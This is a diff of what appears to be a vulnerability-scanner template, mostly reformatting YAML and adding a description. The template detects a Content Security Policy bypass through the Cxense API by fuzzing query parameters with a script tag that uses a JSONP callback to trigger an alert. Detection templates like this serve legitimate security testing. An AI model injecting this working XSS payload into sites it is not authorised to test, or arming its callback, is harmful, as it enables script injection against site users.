@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,cxense-api,vuln
 
+  description: The website's Content Security Policy (CSP), which helps prevent malicious code, can be bypassed through the Cxense API. This could allow an attacker to inject harmful scripts, potentially compromising user data. The IT team should review the Cxense API integration and CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "cxense.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "cxense.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: cxense_api_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: cxense_api_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://api.cxense.com/profile/user/segment?callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://api.cxense.com/profile/user/segment?callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "cxense_api_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "cxense_api_csp_xss == true"
 # digest: 490a0046304402202507aab221d824712743d50cb95e0288121b7e5466a4c13ed0de5c6cafb4c13402205c3da4cb416a07de0ebb2637387512a7f1017c0cc53008052f87a12cab5502c2:922c64590222798bb761d5b6d8e72950
